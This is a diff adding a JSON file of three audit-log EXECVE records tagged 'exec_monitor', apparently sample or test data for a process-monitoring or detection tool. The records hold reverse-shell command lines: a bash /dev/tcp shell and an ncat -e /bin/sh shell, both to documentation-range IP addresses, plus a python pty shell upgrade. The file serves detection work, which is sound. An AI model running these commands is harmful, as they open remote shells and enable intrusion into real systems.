@@ -1,0 +1,53 @@
+[
+  {
+    "type": "EXECVE",
+    "exe": "/usr/bin/bash",
+    "comm": "bash",
+    "proctitle": "bash -i >& /dev/tcp/203.0.113.55/4444 0>&1",
+    "cmdline": "bash -i >& /dev/tcp/203.0.113.55/4444 0>&1",
+    "a0": "bash",
+    "a1": "-i",
+    "a2": "",
+    "name": "",
+    "key": "exec_monitor",
+    "uid": 33,
+    "euid": 33,
+    "auid": 33,
+    "syscall": "execve",
+    "tty": "none"
+  },
+  {
+    "type": "EXECVE",
+    "exe": "/usr/bin/python3",
+    "comm": "python3",
+    "proctitle": "python3 -c import pty; pty.spawn('/bin/bash')",
+    "cmdline": "python3 -c import pty; pty.spawn('/bin/bash')",
+    "a0": "python3",
+    "a1": "-c",
+    "a2": "import pty; pty.spawn('/bin/bash')",
+    "name": "",
+    "key": "exec_monitor",
+    "uid": 1001,
+    "euid": 1001,
+    "auid": 1001,
+    "syscall": "execve",
+    "tty": "none"
+  },
+  {
+    "type": "EXECVE",
+    "exe": "/usr/bin/ncat",
+    "comm": "ncat",
+    "proctitle": "ncat 198.51.100.40 9001 -e /bin/sh",
+    "cmdline": "ncat 198.51.100.40 9001 -e /bin/sh",
+    "a0": "ncat",
+    "a1": "198.51.100.40",
+    "a2": "9001",
+    "name": "",
+    "key": "exec_monitor",
+    "uid": 1001,
+    "euid": 1001,
+    "auid": 1001,
+    "syscall": "execve",
+    "tty": "none"
+  }
+]
